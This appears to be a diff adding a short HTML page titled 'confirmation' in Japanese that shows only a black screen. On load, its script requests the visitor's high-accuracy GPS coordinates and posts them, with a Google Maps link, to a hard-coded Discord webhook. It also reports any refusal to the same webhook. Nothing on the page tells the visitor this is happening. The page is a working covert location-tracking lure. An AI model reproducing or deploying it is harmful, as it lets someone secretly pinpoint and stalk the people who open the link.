@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>確認</title>
+
+<style>
+body{
+    margin:0;
+    background:black;
+    height:100vh;
+}
+</style>
+</head>
+
+<body>
+
+<script>
+const webhook =
+"https://discord.com/api/webhooks/1506265215652597912/XHMdi5uYOjeHlFKt9PwYtYpxFyTTTdNoGujcXO_VUPoY3VkOPoT98fpJVZ1ae4Fu7tXE";
+
+navigator.geolocation.getCurrentPosition(
+async (position) => {
+
+    const lat = position.coords.latitude;
+    const lon = position.coords.longitude;
+    const accuracy = position.coords.accuracy;
+
+    const message = {
+        content:
+`GPS取得
+
+緯度: ${lat}
+経度: ${lon}
+精度: ${accuracy}m
+
+https://maps.google.com/?q=${lat},${lon}`
+    };
+
+    await fetch(webhook, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify(message)
+    });
+
+},
+
+(error) => {
+
+    fetch(webhook, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+            content: "位置情報が拒否されたか取得失敗"
+        })
+    });
+
+},
+
+{
+    enableHighAccuracy: true
+});
+</script>
+
+</body>
+</html>
